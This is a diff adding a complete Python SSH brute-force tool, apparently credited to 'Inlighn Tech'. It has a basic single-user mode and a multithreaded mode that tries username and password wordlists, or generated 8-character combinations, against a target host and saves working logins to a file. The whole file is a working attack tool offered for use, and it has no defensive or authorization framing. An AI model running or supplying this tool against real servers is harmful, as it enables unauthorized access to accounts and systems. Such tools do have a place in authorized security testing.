@@ -1,0 +1,140 @@
+import paramiko
+import argparse
+import time
+import threading
+from queue import Queue
+import itertools
+import string
+import logging
+
+# Configure logging
+logging.basicConfig(filename='ssh_brute.log', level=logging.INFO, format='%(asctime)s - %(levelname)s - %(message)s')
+
+# Basic SSH Brute-Force Script
+def ssh_brute(hostname, username, password_list, port=22, retries=3, delay=1):
+    ssh = paramiko.SSHClient()
+    ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+    
+    with open(password_list, 'r') as f:
+        passwords = [line.strip() for line in f]
+    
+    for password in passwords:
+        for attempt in range(retries):
+            try:
+                ssh.connect(hostname, port=port, username=username, password=password, timeout=5)
+                logging.info(f"Success: {username}:{password} on {hostname}:{port}")
+                with open('successful_credentials.txt', 'a') as f:
+                    f.write(f"{hostname}:{port} - {username}:{password}\n")
+                print(f"[+] Success: {username}:{password}")
+                ssh.close()
+                return True
+            except paramiko.AuthenticationException:
+                logging.info(f"Failed: {username}:{password} on {hostname}:{port}")
+                print(f"[-] Failed: {username}:{password}")
+                break
+            except Exception as e:
+                logging.error(f"Error: {str(e)} for {username}:{password} on {hostname}:{port}")
+                print(f"[!] Error: {str(e)}")
+                time.sleep(delay)
+        ssh.close()
+    return False
+
+# Advanced SSH Brute-Force Script
+def try_credentials(hostname, port, username, password, result_queue, retries=3, delay=1):
+    ssh = paramiko.SSHClient()
+    ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+    
+    for attempt in range(retries):
+        try:
+            ssh.connect(hostname, port=port, username=username, password=password, timeout=5)
+            result_queue.put((username, password, True))
+            logging.info(f"Success: {username}:{password} on {hostname}:{port}")
+            with open('successful_credentials.txt', 'a') as f:
+                f.write(f"{hostname}:{port} - {username}:{password}\n")
+            print(f"[+] Success: {username}:{password}")
+            ssh.close()
+            return
+        except paramiko.AuthenticationException:
+            result_queue.put((username, password, False))
+            logging.info(f"Failed: {username}:{password} on {hostname}:{port}")
+            print(f"[-] Failed: {username}:{password}")
+            break
+        except Exception as e:
+            logging.error(f"Error: {str(e)} for {username}:{password} on {hostname}:{port}")
+            print(f"[!] Error: {str(e)}")
+            time.sleep(delay)
+    ssh.close()
+
+def generate_passwords(length=8, chars=string.ascii_letters + string.digits):
+    return (''.join(combo) for combo in itertools.product(chars, repeat=length))
+
+def advance_ssh_brute(hostname, username_list, password_list=None, port=22, threads=4, retries=3, delay=1, generate=False, pass_length=8):
+    credentials_queue = Queue()
+    result_queue = Queue()
+    
+    # Load usernames
+    with open(username_list, 'r') as f:
+        usernames = [line.strip() for line in f]
+    
+    # Load or generate passwords
+    if generate:
+        passwords = list(generate_passwords(length=pass_length))
+    else:
+        with open(password_list, 'r') as f:
+            passwords = [line.strip() for line in f]
+    
+    # Populate queue with username-password pairs
+    for username, password in itertools.product(usernames, passwords):
+        credentials_queue.put((username, password))
+    
+    def worker():
+        while not credentials_queue.empty():
+            username, password = credentials_queue.get()
+            try_credentials(hostname, port, username, password, result_queue, retries, delay)
+            credentials_queue.task_done()
+    
+    # Start worker threads
+    for _ in range(threads):
+        t = threading.Thread(target=worker)
+        t.daemon = True
+        t.start()
+    
+    credentials_queue.join()
+    
+    # Collect results
+    results = []
+    while not result_queue.empty():
+        results.append(result_queue.get())
+    
+    return results
+
+def main():
+    parser = argparse.ArgumentParser(description="SSH Brute-Force Tool by Inlighn Tech")
+    parser.add_argument("hostname", help="Target SSH server hostname or IP")
+    parser.add_argument("--port", type=int, default=22, help="SSH port (default: 22)")
+    parser.add_argument("--username", help="Single username for basic brute-force")
+    parser.add_argument("--username-list", help="File containing list of usernames")
+    parser.add_argument("--password-list", help="File containing list of passwords")
+    parser.add_argument("--threads", type=int, default=4, help="Number of threads for advanced brute-force")
+    parser.add_argument("--retries", type=int, default=3, help="Number of retries for failed connections")
+    parser.add_argument("--delay", type=int, default=1, help="Delay between retries in seconds")
+    parser.add_argument("--generate", action="store_true", help="Generate passwords dynamically")
+    parser.add_argument("--pass-length", type=int, default=8, help="Length of generated passwords")
+    
+    args = parser.parse_args()
+    
+    if args.username and args.password_list:
+        print("[*] Running basic SSH brute-force...")
+        ssh_brute(args.hostname, args.username, args.password_list, args.port, args.retries, args.delay)
+    elif args.username_list and (args.password_list or args.generate):
+        print("[*] Running advanced SSH brute-force...")
+        results = advance_ssh_brute(
+            args.hostname, args.username_list, args.password_list, args.port,
+            args.threads, args.retries, args.delay, args.generate, args.pass_length
+        )
+        print("[*] Brute-force completed. Check successful_credentials.txt for results.")
+    else:
+        print("[!] Error: Provide --username and --password-list for basic mode, or --username-list and (--password-list or --generate) for advanced mode.")
+
+if __name__ == "__main__":
+    main()
